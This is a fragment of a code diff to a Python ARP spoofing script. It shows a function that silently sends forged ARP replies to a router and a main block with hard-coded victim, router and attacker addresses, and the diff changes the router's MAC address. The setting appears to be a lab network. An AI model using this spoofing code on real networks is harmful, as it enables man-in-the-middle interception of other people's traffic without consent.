@@ -40,13 +40,15 @@ def router_spoof(router_ip, router_mac, fake_mac, fake_ip):
     # Send the packet to the router (silent mode)
     send(arp_reply, verbose=False)
 
+
+
 # Check if the script is being executed directly (not imported as a module)
 if __name__ == "__main__":
     # Define IP and MAC addresses (can be parameterized for flexibility)
     victim_ip = "10.0.2.3"          # Victim's IP address
     victim_mac = "08:00:27:55:44:07"       # Victim's MAC address
     router_ip = "10.0.2.1"           # Router's IP address
-    router_mac = "00:0c:29:c5:4a:2b"      # Router's MAC address
+    router_mac = "52:54:00:12:35:00"      # Router's MAC address
     attacker_mac = "08:00:27:7e:0b:90"    # Attacker's MAC address
 
     try:
